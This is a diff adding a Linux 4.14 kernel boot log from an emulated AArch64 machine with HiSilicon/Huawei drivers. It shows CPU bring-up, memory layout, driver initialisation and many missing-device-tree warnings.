@@ -1,0 +1,1260 @@
+[    0.000000s][pid:0,cpu0,swapper,0]Booting Linux on physical CPU 0x0
+[    0.000000s][pid:0,cpu0,swapper,1]Linux version 4.14.116 (fangqiyu@family-server) (gcc version 8.4.0 (Buildroot 2020.02-00011-g7ea8a52)) #13 SMP PREEMPT Wed Dec 9 09:03:44 CST 2026
+[    0.000000s][pid:0,cpu0,swapper,2]Boot CPU: AArch64 Processor [414fd0b1]
+[    0.000000s][pid:0,cpu0,swapper,3]Machine model: linux,dummy-virt
+[    0.000000s][pid:0,cpu0,swapper,4]earlycon: pl11 at MMIO 0x0000000009000000 (options '')
+[    0.000000s][pid:0,cpu0,swapper,5]bootconsole [pl11] enabled
+[    0.000000s][pid:0,cpu0,swapper,6]hhee enable = 0.
+[    0.000000s][pid:0,cpu0,swapper,1]psci: probing for conduit method from DT.
+[    0.000000s][pid:0,cpu0,swapper,2]psci: PSCIv1.1 detected in firmware.
+[    0.000000s][pid:0,cpu0,swapper,3]psci: Using standard PSCI v0.2 function IDs
+[    0.000000s][pid:0,cpu0,swapper,4]psci: Trusted OS migration not required
+[    0.000000s][pid:0,cpu0,swapper,5]psci: SMC Calling Convention v1.0
+[    0.000000s][pid:0,cpu0,swapper,6]random: get_random_bytes called from start_kernel+0x98/0x3f4 with crng_init=0
+[    0.000000s][pid:0,cpu0,swapper,7]percpu: Embedded 24 pages/cpu s59096 r8192 d31016 u98304
+[    0.000000s][pid:0,cpu0,swapper,0]Detected PIPT I-cache on CPU0
+[    0.000000s][pid:0,cpu0,swapper,1]CPU features: enabling workaround for Mismatched cache type
+[    0.000000s][pid:0,cpu0,swapper,2]Built 1 zonelists, mobility grouping on.  Total pages: 387072
+[    0.000000s][pid:0,cpu0,swapper,3]PID hash table entries: 4096 (order: 3, 32768 bytes)
+[    0.000000s][pid:0,cpu0,swapper,4]Dentry cache hash table entries: 262144 (order: 9, 2097152 bytes)
+[    0.000000s][pid:0,cpu0,swapper,5]Inode-cache hash table entries: 131072 (order: 8, 1048576 bytes)
+[    0.000000s][pid:0,cpu0,swapper,6]software IO TLB: mapped [mem 0x99700000-0x9d700000] (64MB)
+[    0.000000s][pid:0,cpu0,swapper,7]Memory: 1425896K/1572864K available (21758K kernel code, 4280K rwdata, 10216K rodata, 4032K init, 6682K bss, 146968K reserved, 0K cma-reserved)
+[    0.000000s][pid:0,cpu0,swapper,8]Virtual kernel memory layout:
+[    0.000000s][pid:0,cpu0,swapper,9]    modules : 0xffffff8000000000 - 0xffffff8008000000   (   128 MB)
+[    0.000000s][pid:0,cpu0,swapper,0]    vmalloc : 0xffffff8008000000 - 0xffffffbe87ff0000   (   249 GB)
+[    0.000000s][pid:0,cpu0,swapper,1]      .text : 0xffffff882c680000 - 0xffffff882dbc0000   ( 21760 KB)
+[    0.000000s][pid:0,cpu0,swapper,2]    .rodata : 0xffffff882dbc4000 - 0xffffff882e5e0000   ( 10352 KB)
+[    0.000000s][pid:0,cpu0,swapper,3]      .init : 0xffffff882e5e0000 - 0xffffff882e9d0000   (  4032 KB)
+[    0.000000s][pid:0,cpu0,swapper,4]      .data : 0xffffff882e9d3000 - 0xffffff882ee01008   (  4281 KB)
+[    0.000000s][pid:0,cpu0,swapper,5]       .bss : 0xffffff882ee01008 - 0xffffff882f487c05   (  6683 KB)
+[    0.000000s][pid:0,cpu0,swapper,6]    prmem   : 0xffffffbe87ff0000 - 0xffffffbebfff0000   (   896 MB)
+[    0.000000s][pid:0,cpu0,swapper,7]    fixed   : 0xffffffbefe7fd000 - 0xffffffbefec00000   (  4108 KB)
+[    0.000000s][pid:0,cpu0,swapper,8]    PCI I/O : 0xffffffbefee00000 - 0xffffffbeffe00000   (    16 MB)
+[    0.000000s][pid:0,cpu0,swapper,9]    vmemmap : 0xffffffbf00000000 - 0xffffffc000000000   (     4 GB maximum)
+[    0.000000s][pid:0,cpu0,swapper,0]              0xffffffbf15000000 - 0xffffffbf16800000   (    24 MB actual)
+[    0.000000s][pid:0,cpu0,swapper,1]    memory  : 0xffffffc540000000 - 0xffffffc5a0000000   (  1536 MB)
+[    0.000000s][pid:0,cpu0,swapper,2]SLUB: HWalign=64, Order=0-3, MinObjects=0, CPUs=8, Nodes=1
+[    0.000000s][pid:0,cpu0,swapper,3]prmem : status initializaed to no_hhee
+[    0.000000s][pid:0,cpu0,swapper,4]prmem : preloaded 2048 prmem_nodes
+[    0.000000s][pid:0,cpu0,swapper,5][mntn_dump]:<bbox fail>get_mntn_dump_reserve_addr: dts node(/reserved-memory/mntndump) not found
+[    0.000000s][pid:0,cpu0,swapper,6][mntn_dump]:<bbox fail>mntn_dump_init: reserve addr is NULL
+[    0.000000s][pid:0,cpu0,swapper,7][mntn_dump]:<bbox fail>register_mntn_dump: module id[7] fail
+[    0.000000s][pid:0,cpu0,swapper,8][blackbox]:<bbox fail>[rdr_hisiap_early_init]register_mntn_dump error
+[    0.000000s][pid:0,cpu0,swapper/0,9]Preemptible hierarchical RCU implementation.
+[    0.000000s][pid:0,cpu0,swapper/0,0]	RCU dyntick-idle grace-period acceleration is enabled.
+[    0.000000s][pid:0,cpu0,swapper/0,1]	Tasks RCU enabled.
+[    0.000000s][pid:0,cpu0,swapper/0,2]NR_IRQS: 64, nr_irqs: 64, preallocated irqs: 0
+[    0.000000s][pid:0,cpu0,swapper/0,3]GICv2m: range[mem 0x08020000-0x08020fff], SPI[80:143]
+[    0.000000s][pid:0,cpu0,swapper/0,4]arch_timer: cp15 timer(s) running at 62.50MHz (virt).
+[    0.000000s][pid:0,cpu0,swapper/0,5]clocksource: arch_sys_counter: mask: 0xffffffffffffff max_cycles: 0x1cd42e208c, max_idle_ns: 881590405314 ns
+[    0.000000s][pid:0,cpu0,swapper/0,6]sched_clock: 56 bits at 62MHz, resolution 16ns, wraps every 4398046511096ns
+[    0.000000s][pid:0,cpu0,swapper/0,7]clocksource: Switched to clocksource arch_sys_counter
+[    0.000000s][pid:0,cpu0,swapper/0,8]Console: colour dummy device 80x25
+[    0.000000s][pid:0,cpu0,swapper/0,9][dfx_bootup_keypoint]:<bbox fail>value[99] is invalid
+[    0.000000s][pid:0,cpu0,swapper/0,0]Calibrating delay loop (skipped), value calculated using timer frequency.. 125.00 BogoMIPS (lpj=250000)
+[    0.000000s][pid:0,cpu0,swapper/0,1]pid_max: default: 32768 minimum: 301
+[    0.000000s][pid:0,cpu0,swapper/0,2]Security Framework initialized
+[    0.000000s][pid:0,cpu0,swapper/0,3]SELinux:  Initializing.
+[    0.000000s][pid:0,cpu0,swapper/0,5][dfx_bootup_keypoint]:<bbox fail>value[101] is invalid
+[    0.000000s][pid:0,cpu0,swapper/0,6]Mount-cache hash table entries: 4096 (order: 3, 32768 bytes)
+[    0.000000s][pid:0,cpu0,swapper/0,7]Mountpoint-cache hash table entries: 4096 (order: 3, 32768 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,8]/cpus/cpu-map: empty cluster
+[    0.000000s][pid:1,cpu0,swapper/0,9]/cpus/cpu@0 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,0]/cpus/cpu@1 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,1]/cpus/cpu@2 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,2]/cpus/cpu@3 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,3]/cpus/cpu@4 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,4]/cpus/cpu@5 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,5]/cpus/cpu@6 missing reg property
+[    0.000000s][pid:1,cpu0,swapper/0,6]/cpus/cpu@7 missing reg property
+[    0.000000s][pid:0,cpu0,swapper/0,7]NOHZ: local_softirq_pending 02
+[    0.000000s][pid:0,cpu0,swapper/0,8]NOHZ: local_softirq_pending 02
+[    0.000000s][pid:1,cpu0,swapper/0,9]ASID allocator initialised with 65536 entries
+[    0.000000s][pid:0,cpu0,swapper/0,0]NOHZ: local_softirq_pending 02
+[    0.000000s][pid:1,cpu0,swapper/0,1]Hierarchical SRCU implementation.
+[    0.000000s][pid:1,cpu0,swapper/0,2][dfx_bootup_keypoint]:<bbox fail>NOT FOUND device node 'hisilicon,hisifb'!
+[    0.000000s][pid:1,cpu0,swapper/0,3][dfx_bootup_keypoint]:<bbox fail>value[75] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,4][blackbox]:<bbox fail>[get_dfx_core_size], cannot find rdr_ap_adapter node in dts
+[    0.000000s][pid:1,cpu0,swapper/0,5][mntn_dump]:<bbox fail>get_mntn_dump_reserve_addr: dts node(/reserved-memory/mntndump) not found
+[    0.000000s][pid:1,cpu0,swapper/0,6][mntn_dump]:<bbox fail>mntn_dump_init: reserve addr is NULL
+[    0.000000s][pid:1,cpu0,swapper/0,7][mntn_dump]:<bbox fail>get_mntn_dump_reserve_addr: dts node(/reserved-memory/mntndump) not found
+[    0.000000s][pid:1,cpu0,swapper/0,8][mntn_dump]:<bbox fail>mntn_dump_init: reserve addr is NULL
+[    0.000000s][pid:1,cpu0,swapper/0,9][mntn_dump]:<bbox fail>register_mntn_dump: module id[2] fail
+[    0.000000s][pid:1,cpu0,swapper/0,0][memory_dump]:kernel_dump_init: fail to get reserve memory
+[    0.000000s][pid:1,cpu0,swapper/0,1]smp: Bringing up secondary CPUs ...
+[    0.000000s][pid:0,cpu1,swapper/1,2]Detected PIPT I-cache on CPU1
+[    0.000000s][pid:0,cpu1,swapper/1,3]CPU1: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu2,swapper/2,4]Detected PIPT I-cache on CPU2
+[    0.000000s][pid:0,cpu2,swapper/2,5]CPU2: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu3,swapper/3,6]Detected PIPT I-cache on CPU3
+[    0.000000s][pid:0,cpu3,swapper/3,7]CPU3: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu4,swapper/4,8]Detected PIPT I-cache on CPU4
+[    0.000000s][pid:0,cpu4,swapper/4,9]CPU4: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu5,swapper/5,0]Detected PIPT I-cache on CPU5
+[    0.000000s][pid:0,cpu5,swapper/5,1]CPU5: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu6,swapper/6,2]Detected PIPT I-cache on CPU6
+[    0.000000s][pid:0,cpu6,swapper/6,3]CPU6: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:0,cpu7,swapper/7,4]Detected PIPT I-cache on CPU7
+[    0.000000s][pid:0,cpu7,swapper/7,5]CPU7: Booted secondary processor [414fd0b1]
+[    0.000000s][pid:1,cpu0,swapper/0,6]smp: Brought up 1 node, 8 CPUs
+[    0.000000s][pid:1,cpu0,swapper/0,7]SMP: Total of 8 processors activated.
+[    0.000000s][pid:1,cpu0,swapper/0,8]CPU features: detected feature: Privileged Access Never
+[    0.000000s][pid:1,cpu0,swapper/0,9]CPU features: detected feature: 32-bit EL0 Support
+[    0.000000s][pid:1,cpu0,swapper/0,0]CPU features: detected feature: Speculative Store Bypassing Safe (SSBS)
+[    0.000000s][pid:1,cpu0,swapper/0,1]CPU features: detected feature: Data cache clean to the PoU not required for I/D coherence
+[    0.000000s][pid:1,cpu0,swapper/0,2]CPU: All CPU(s) started at EL1
+[    0.000000s][pid:12,cpu0,migration/0,3]alternatives: patching kernel code
+[    0.000000s][pid:1,cpu0,swapper/0,4]CPU7: update max cpu_capacity 1024
+[    0.000000s][pid:1,cpu0,swapper/0,5]NOT FOUND device node 'prktimer'!
+[    0.000000s][pid:1,cpu0,swapper/0,6][dfx_bootup_keypoint]:<bbox fail>value[77] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,7]Registered cp15_barrier emulation handler
+[    0.000000s][pid:1,cpu0,swapper/0,8]Registered setend emulation handler
+[    0.000000s][pid:31,cpu3,kworker/3:0,9]CPU3: update max cpu_capacity 1024
+[    0.000000s][pid:1,cpu0,swapper/0,0]clocksource: jiffies: mask: 0xffffffff max_cycles: 0xffffffff, max_idle_ns: 7645041785100000 ns
+[    0.000000s][pid:1,cpu0,swapper/0,1]futex hash table entries: 2048 (order: 5, 131072 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,2]pinctrl core: initialized pinctrl subsystem
+[    0.000000s][pid:1,cpu0,swapper/0,3][ap_ipc]:ipc_mdev_init init!
+[    0.000000s][pid:1,cpu0,swapper/0,4][dfx_bootup_keypoint]:<bbox fail>value[79] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,5][blackbox]:>>>>>enter blackbox rdr_init: 0586
+[    0.000000s][pid:1,cpu0,swapper/0,6][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu0,swapper/0,7][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu0,swapper/0,8][blackbox]:<bbox fail>init environment faild
+[    0.000000s][pid:1,cpu0,swapper/0,9][blackbox]:<<<<<exit  blackbox rdr_init: 0640
+[    0.000000s][pid:1,cpu0,swapper/0,0]NET: Registered protocol family 16
+[    0.000000s][pid:1,cpu0,swapper/0,1][dfx_bootup_keypoint]:<bbox fail>value[81] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,2]schedtune: configured to support 10 boost groups
+[    0.000000s][pid:1,cpu7,swapper/0,3]cpuidle: using governor menu
+[    0.000000s][pid:1,cpu7,swapper/0,4][dfx_bootup_keypoint]:<bbox fail>value[83] is invalid
+[    0.000000s][pid:1,cpu7,swapper/0,5][blackbox]:<bbox fail>[get_timeout_period_from_dts], cannot find rdr_ap_adapter node in dts!
+[    0.000000s][pid:1,cpu7,swapper/0,6][blackbox]:<bbox fail>[hisi_ap_hook_init], get_timeout_period_from_dts failed!
+[    0.000000s][pid:1,cpu7,swapper/0,7][dfx_bootup_keypoint]:<bbox fail>value[85] is invalid
+[    0.000000s][pid:1,cpu7,swapper/0,8]hw-breakpoint: found 6 breakpoint and 4 watchpoint registers.
+[    0.000000s][pid:1,cpu7,swapper/0,9]DMA: preallocated 256 KiB pool for atomic allocations
+[    0.000000s][pid:1,cpu7,swapper/0,0]can't find sysctrl, get bootdevice failed
+[    0.000000s][pid:1,cpu7,swapper/0,1]Serial: AMBA PL011 UART driver
+[    0.000000s][pid:1,cpu7,swapper/0,2][dfx_bootup_keypoint]:<bbox fail>value[87] is invalid
+[    0.000000s][pid:1,cpu7,swapper/0,3]hisi_drm_driver_init: no compatible node found.
+[    0.000000s][pid:1,cpu7,swapper/0,4]pm_drvinit: lowpm_func No compatible node found
+[    0.000000s][pid:1,cpu7,swapper/0,5]pm_init: pm_drvinit failed!
+[    0.000000s][pid:1,cpu7,swapper/0,6][I/huawei_pmic] rt5112_module_init enter
+[    0.000000s][pid:1,cpu7,swapper/0,7][I/huawei_pmic] fan53880_module_init enter
+[    0.000000s][pid:1,cpu7,swapper/0,8]uart-pl011 9000000.pl011: UART0 not have clock-rate value in dts!
+[    0.000000s][pid:1,cpu7,swapper/0,9]uart-pl011 9000000.pl011: pl011_probe can not get clk freq!
+[    0.000000s][pid:1,cpu7,swapper/0,0]uart-pl011 9000000.pl011: pl011_setup_port get pinctrl failed!! (continuing)
+[    0.000000s][pid:1,cpu7,swapper/0,1]uart-pl011 9000000.pl011: get reset-enable-flag fail
+[    0.000000s][pid:1,cpu7,swapper/0,2]uart-pl011 9000000.pl011: pl011_setup_port can not enable reset function!
+[    0.000000s][pid:1,cpu7,swapper/0,3]uart-pl011 9000000.pl011: don't have console-fifo-enable!
+[    0.000000s][pid:1,cpu7,swapper/0,4]uart-pl011 9000000.pl011: hisi_pl011_probe_console_enable:prepare fifo cfg fail
+[    0.000000s][pid:1,cpu7,swapper/0,5]9000000.pl011: ttyAMA0 at MMIO 0x9000000 (irq = 39, base_baud = 0) is a PL011 rev1
+[    0.000000s][pid:1,cpu7,swapper/0,6]console [ttyAMA0] enabled
+[    0.000000s][pid:1,cpu7,swapper/0,6]console [ttyAMA0] enabled
+[    0.000000s][pid:1,cpu7,swapper/0,7]bootconsole [pl11] disabled
+[    0.000000s][pid:1,cpu7,swapper/0,7]bootconsole [pl11] disabled
+[    0.000000s][pid:1,cpu7,swapper/0,8][dfx_bootup_keypoint]:<bbox fail>value[89] is invalid
+[    0.000000s][pid:1,cpu4,swapper/0,9]pl061_gpio 9030000.pl061: PL061 GPIO chip @0x0000000009030000 registered
+[    0.000000s][pid:1,cpu4,swapper/0,0]vgaarb: loaded
+[    0.000000s][pid:1,cpu7,swapper/0,1][I/DSM] dsm_init called, ret 0
+[    0.000000s][pid:1,cpu7,swapper/0,2]SCSI subsystem initialized
+[    0.000000s][pid:1,cpu7,swapper/0,3]usbcore: registered new interface driver usbfs
+[    0.000000s][pid:1,cpu7,swapper/0,4]usbcore: registered new interface driver hub
+[    0.000000s][pid:1,cpu7,swapper/0,5]usbcore: registered new device driver usb
+[    0.000000s][pid:1,cpu7,swapper/0,6]media: Linux media interface: v0.10
+[    0.000000s][pid:1,cpu7,swapper/0,7]Linux video capture interface: v2.00
+[    0.000000s][pid:1,cpu7,swapper/0,8][CAMERA]INFO: rt5112_module_init enter.
+[    0.000000s]
+[    0.000000s][pid:1,cpu7,swapper/0,9][CAMERA]INFO: fan53880_module_init enter.
+[    0.000000s]
+[    0.000000s][pid:1,cpu7,swapper/0,0]Idlesleep: maybe idle sleep vote not supported
+[    0.000000s][pid:1,cpu1,swapper/0,1][ap_ipc]:hisi_rproc_rx_register:invalid rproc xfer:0
+[    0.000000s][pid:1,cpu1,swapper/0,2]adc_driver_init:RPROC_MONITOR_REGISTER failed
+[    0.000000s][pid:1,cpu1,swapper/0,3][dfx_bootup_keypoint]:<bbox fail>value[81] is invalid
+[    0.000000s][pid:1,cpu1,swapper/0,4]enter rdr_lpm3_init
+[    0.000000s][pid:1,cpu1,swapper/0,5]g_sctrl_base: ffffff8008059000
+[    0.000000s][pid:1,cpu1,swapper/0,6][ap_ipc]:hisi_rproc_rx_register:invalid rproc xfer:1
+[    0.000000s][pid:1,cpu1,swapper/0,7]<bbox fail>rdr_lpm3_init:RPROC_MONITOR_REGISTER failed
+[    0.000000s][pid:1,cpu1,swapper/0,8]isp_fstcma_init: +
+[    0.000000s][pid:1,cpu1,swapper/0,9][ispcpe][hippcom_init] +
+[    0.000000s][pid:1,cpu1,swapper/0,0][ispcpe][hippcom_earlydts_init] +
+[    0.000000s][pid:1,cpu1,swapper/0,1][ispcpe][hippcom_earlydts_init] Failed : hisilicon,ippcom.of_find_compatible_node.0000000000000000
+[    0.000000s][pid:1,cpu1,swapper/0,2][ispcpe][hippcom_init] Failed : hippcom_earlydts_init.-6
+[    0.000000s][pid:1,cpu1,swapper/0,3][I/hall] [hall_init]hall init
+[    0.000000s][pid:1,cpu1,swapper/0,4][I/color_sensor] [color_sensor_init]color_sensor init
+[    0.000000s][pid:1,cpu1,swapper/0,5]tcpc_class_init_1.1.6_Huawei
+[    0.000000s][pid:1,cpu1,swapper/0,6]SVDM supported mode [0]: name = DisplayPort, svid = 0xff01
+[    0.000000s][pid:1,cpu1,swapper/0,7]dpm_check_supported_modes : found disorder
+[    0.000000s][pid:1,cpu1,swapper/0,8]TCPC class init OK
+[    0.000000s][pid:1,cpu1,swapper/0,9]Init Richtek RegMap
+[    0.000000s][pid:1,cpu1,swapper/0,0][I/power_sysfs] group hw_power/power_event create succ
+[    0.000000s][pid:1,cpu1,swapper/0,1][I/power_sysfs] group hw_power/power_log create succ
+[    0.000000s][pid:1,cpu1,swapper/0,2][E/power_dts] compatible huawei,charger get fail
+[    0.000000s][pid:1,cpu1,swapper/0,3][E/power_dts] compatible huawei,charger get fail
+[    0.000000s][pid:1,cpu1,swapper/0,4][E/power_dts] compatible huawei,charger get fail
+[    0.000000s][pid:1,cpu1,swapper/0,5][E/power_dts] compatible huawei,charger get fail
+[    0.000000s][pid:1,cpu1,swapper/0,6][I/power_cali] total_ops=1 name=dc ops register ok
+[    0.000000s][pid:1,cpu1,swapper/0,7][I/power_genl] name=DC_AUTH targer=1 n_easy_ops=1 n_normal_ops=0 register ok
+[    0.000000s][pid:1,cpu1,swapper/0,8][I/power_genl] name=WLRX_AUTH targer=1 n_easy_ops=1 n_normal_ops=0 register ok
+[    0.000000s][pid:1,cpu1,swapper/0,9][I/power_genl] name=WLTX_AUTH targer=1 n_easy_ops=1 n_normal_ops=0 register ok
+[    0.000000s][pid:1,cpu7,swapper/0,0]hwxcollie: init_hw_xcollie success
+[    0.000000s][pid:69,cpu1,hwxcollie,1]hwxcollie: thread start run
+[    0.000000s][pid:1,cpu7,swapper/0,2]Advanced Linux Sound Architecture Driver Initialized.
+[    0.000000s][pid:1,cpu7,swapper/0,3]Bluetooth: Core ver 2.22
+[    0.000000s][pid:1,cpu7,swapper/0,4]NET: Registered protocol family 31
+[    0.000000s][pid:1,cpu7,swapper/0,5]Bluetooth: HCI device and connection manager initialized
+[    0.000000s][pid:1,cpu7,swapper/0,6]Bluetooth: HCI socket layer initialized
+[    0.000000s][pid:1,cpu7,swapper/0,7]Bluetooth: L2CAP socket layer initialized
+[    0.000000s][pid:1,cpu0,swapper/0,8][CAMERA]INFO: enter hicam_buf_init_module
+[    0.000000s][pid:1,cpu4,swapper/0,9][dfx_bootup_keypoint]:<bbox fail>value[83] is invalid
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/DSM] client dsm_audio_info register success
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/DSM] client dsm_smartpa register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/DSM] client dsm_anc_hs register success
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/power_sysfs] group hw_power/power_ui create succ
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/power_sysfs] group hw_power/power_cali create succ
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/DSM] client dsm_cpu_buck register success
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/power_dsm] dsm_cpu_buck dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/DSM] client dsm_usb register success
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/power_dsm] dsm_usb dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/DSM] client dsm_battery_detect register success
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/power_dsm] dsm_battery_detect dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/DSM] client dsm_battery register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/power_dsm] dsm_battery dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/DSM] client dsm_charge_monitor register success
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/power_dsm] dsm_charge_monitor dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/DSM] client superswitch register success
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/power_dsm] superswitch dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/DSM] client dsm_smpl register success
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/power_dsm] dsm_smpl dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/DSM] client dsm_pd_richtek register success
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/power_dsm] dsm_pd_richtek dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/DSM] client dsm_pd register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/power_dsm] dsm_pd dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/DSM] client dsm_usb_short_circuit_protect register success
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/power_dsm] dsm_usb_short_circuit_protect dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/DSM] client dsm_pmu_ocp register success
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/power_dsm] dsm_pmu_ocp dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/DSM] client dsm_pmu_irq register success
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/power_dsm] dsm_pmu_irq dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/DSM] client dsm_direct_charge_sc register success
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/power_dsm] dsm_direct_charge_sc dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/DSM] client dsm_vibrator register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/power_dsm] dsm_vibrator dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/DSM] client dsm_lightstrap register success
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/power_dsm] dsm_lightstrap dsm register ok
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/power_sysfs] group hw_power/power_devices create succ
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/power_sysfs] group hw_power/adapter create succ
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/adapter_prot] total_ops=1 type=1:hw_fcp ops register ok
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/adapter_prot] total_ops=2 type=0:hw_scp ops register ok
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/adapter_prot] total_ops=3 type=2:hw_pd ops register ok
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/power_sysfs] group hw_power/wireless create succ
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/wireless_prot] total_ops=1 type=0:hw_qi ops register ok
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/power_cali] total_ops=2 name=coul ops register ok
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/power_sysfs] group hw_power/vbus_channel create succ
+[    0.000000s][pid:1,cpu4,swapper/0,4][E/power_dts] compatible huawei,wireless_fw get fail
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/power_sysfs] group hw_power/wireless_fw create succ
+[    0.000000s][pid:1,cpu4,swapper/0,6]clocksource: Switched to clocksource arch_sys_counter
+[    0.000000s][pid:1,cpu4,swapper/0,7]VFS: Disk quotas dquot_6.6.0
+[    0.000000s][pid:1,cpu4,swapper/0,8]VFS: Dquot-cache hash table entries: 512 (order 0, 4096 bytes)
+[    0.000000s][pid:1,cpu4,swapper/0,9]FS-Cache: Loaded
+[    0.000000s][pid:1,cpu4,swapper/0,0]ipa_sensors_info node not found
+[    0.000000s][pid:1,cpu4,swapper/0,1][dfx_bootup_keypoint]:<bbox fail>value[85] is invalid
+[    0.000000s][pid:1,cpu4,swapper/0,2]hisi secs power ctrl init
+[    0.000000s][pid:1,cpu4,swapper/0,3]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,4]gps_bcm_common_init, can't find node huawei,gps_power
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/wireless_tst_hardware] register chk_reverse_cp ops
+[    0.000000s][pid:1,cpu4,swapper/0,6]NET: Registered protocol family 2
+[    0.000000s][pid:1,cpu4,swapper/0,7]IP idents hash table entries: 32768 (order: 6, 262144 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,8]TCP established hash table entries: 16384 (order: 5, 131072 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,9]TCP bind hash table entries: 16384 (order: 6, 262144 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,0]TCP: Hash tables configured (established 16384 bind 16384)
+[    0.000000s][pid:1,cpu0,swapper/0,1]UDP hash table entries: 1024 (order: 3, 32768 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,2]UDP-Lite hash table entries: 1024 (order: 3, 32768 bytes)
+[    0.000000s][pid:1,cpu0,swapper/0,3]NET: Registered protocol family 1
+[    0.000000s][pid:1,cpu0,swapper/0,5][dfx_bootup_keypoint]:<bbox fail>value[87] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,6]([tzdriver] 1, swapper/0)load_hw_info: no trusted_core compatible node found
+[    0.000000s][pid:1,cpu0,swapper/0,7][I/power_sysfs] group hw_power/interface create succ
+[    0.000000s][pid:1,cpu0,swapper/0,8][E/power_dts] compatible huawei,vbus_monitor get fail
+[    0.000000s][pid:1,cpu0,swapper/0,9][I/power_sysfs] group hw_power/vbus create succ
+[    0.000000s][pid:1,cpu0,swapper/0,0][I/power_vote] vote object vbus_monitor create ok
+[    0.000000s][pid:1,cpu0,swapper/0,1][I/power_sysfs] group hw_power/soc_control create succ
+[    0.000000s][pid:1,cpu0,swapper/0,2]Trying to unpack rootfs image as initramfs...
+[    0.000000s][1970:01:01 00:00:01][pid:1,cpu0,swapper/0,3]Freeing initrd memory: 1196K
+[    0.000000s][pid:1,cpu0,swapper/0,4][CAMERA]INFO: enter hicam_buf_v3_init_module
+[    0.000000s][pid:1,cpu0,swapper/0,5][dfx_bootup_keypoint]:<bbox fail>value[89] is invalid
+[    0.000000s][pid:1,cpu0,swapper/0,6]efuse_get_atrr_from_dts: No efusec compatible node found.
+[    0.000000s][pid:1,cpu0,swapper/0,7]enter func security_info_driver_init
+[    0.000000s][pid:1,cpu0,swapper/0,8]success
+[    0.000000s][pid:1,cpu7,swapper/0,9]hw perfevents: enabled with armv8_pmuv3 PMU driver, 7 counters available
+[    0.000000s][pid:1,cpu4,swapper/0,0]audit: initializing netlink subsys (disabled)
+[    0.000000s][pid:112,cpu4,kauditd,1]audit: type=2000 audit(1.080:1): state=initialized audit_enabled=0 res=1
+[    0.000000s][pid:1,cpu6,swapper/0,2]workingset: timestamp_bits=45 max_order=19 bucket_order=0
+[    0.000000s][pid:1,cpu6,swapper/0,3]zbud: loaded
+[    0.000000s][pid:1,cpu6,swapper/0,4][fm][file_map_init]file map module init ok
+[    0.000000s][pid:1,cpu5,swapper/0,5]Registering sdcardfs 0.1
